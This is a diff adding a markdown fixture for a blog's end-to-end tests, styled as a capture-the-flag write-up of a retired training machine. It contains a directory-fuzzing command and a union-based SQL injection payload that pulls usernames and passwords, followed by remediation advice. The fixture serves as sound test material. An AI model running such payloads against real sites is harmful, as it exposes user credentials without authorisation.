@@ -1,0 +1,43 @@
+---
+title: Fixture box, SQL injection to admin
+date: 2026-10-02
+category: htb
+tags: [web, sqli]
+summary: A union-based SQL injection in a search filter exposed admin hashes on a retired training machine.
+tldr: Search filter → union SQLi → admin hash → login → file upload → shell.
+featured: true
+---
+
+## Summary
+
+A fixture post for the end-to-end tests. It is never built into the real site.
+
+## Scope
+
+One retired machine.
+
+## Recon
+
+```bash
+ffuf -u https://target.example/FUZZ -w words.txt -mc 200,301
+```
+
+## Exploitation
+
+```python
+payload = "' UNION SELECT username, password FROM users-- -"
+print(payload)  # union-based
+```
+
+## Impact (CVSS)
+
+Full read access to the users table.
+
+## Remediation
+
+- Use parameterised queries.
+- Remove verbose SQL errors.
+
+## Lessons
+
+Read the error messages.
